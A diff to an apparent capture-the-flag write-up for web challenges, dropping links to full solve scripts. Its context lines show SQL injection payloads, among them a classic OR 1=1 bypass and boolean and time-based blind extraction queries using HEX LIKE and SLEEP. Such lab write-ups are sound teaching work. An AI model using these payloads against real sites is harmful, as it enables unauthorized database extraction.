@@ -40,8 +40,7 @@ the basis of every session mechanism.
 
 **11 — Stateful anti-CSRF tokens.**
 Each response hands you a fresh token you must send with the next request. The trick is to
-*rotate* it every round rather than reuse the first one
-(full script: [`solve_web11.py`](./solve_web11.py)):
+*rotate* it every round rather than reuse the first one:
 
 ```python
 tok = login()["csrf"]
@@ -82,7 +81,7 @@ foo' OR 1=1 -- -
 ```
 
 **19 — Boolean blind.** No output, only success/failure. Ask one true/false question per hex
-nibble and rebuild the flag (full script: [`solve_web19.py`](./solve_web19.py)):
+nibble and rebuild the flag:
 
 ```python
 payload = "1' and (select 1 from secret where HEX(asecret) LIKE '{}%')='1"
@@ -92,7 +91,7 @@ for c in "0123456789abcdef":
 ```
 
 **20 — Time-based blind.** Not even success/failure — only *how long* the server takes. A
-deliberate `SLEEP(1)` becomes the oracle (full script: [`solve_web20.py`](./solve_web20.py)):
+deliberate `SLEEP(1)` becomes the oracle:
 
 ```python
 q = f"1' AND (SELECT SLEEP(1) FROM flags WHERE HEX(flag) LIKE '{result+c}%')='1"
